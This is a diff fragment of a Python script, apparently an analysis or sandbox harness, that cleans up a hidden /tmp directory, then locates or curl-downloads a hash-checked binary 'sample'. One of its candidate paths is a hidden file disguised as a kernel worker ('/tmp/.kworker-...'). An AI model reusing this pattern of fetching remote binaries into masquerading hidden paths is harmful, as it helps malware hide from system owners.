@@ -1,0 +1,19 @@
+O('=== PART2 CONTROLLED NO-PTRACE RUN ===')
+try:
+ if os.path.isdir('/tmp/.w102env-1116731'):
+  e=os.listdir('/tmp/.w102env-1116731');O('W102ENV1116731 ents='+repr(e))
+  if not e:os.rmdir('/tmp/.w102env-1116731');O('W102ENV1116731 rmdir OK')
+except Exception as ex:O('W102ENV1116731 ERR '+str(ex))
+src=None
+for c in (S0,SB,'/tmp/.kworker-u8-ac0e-1116731',S):
+ if os.path.exists(c):
+  z=os.path.getsize(c);h=H(c) if z==SZ else '-'
+  O('CAND %s size=%d sha=%s ok=%s'%(c,z,h,str(h==SH)))
+  if h==SH and src is None:src=c
+if src is None:
+ O('DL '+X("curl -sS -m 180 -o '%s' '%s' 2>&1"%(S,U)).strip()[:200])
+ if os.path.exists(S) and H(S)==SH:src=S
+if src is None:
+ O('DL2 '+X("curl -sS -m 180 -o '%s' '%s' 2>&1"%(S,U2)).strip()[:200])
+ if os.path.exists(S) and H(S)==SH:src=S
+if src is None:O('V102NOP NOSAMPLE')
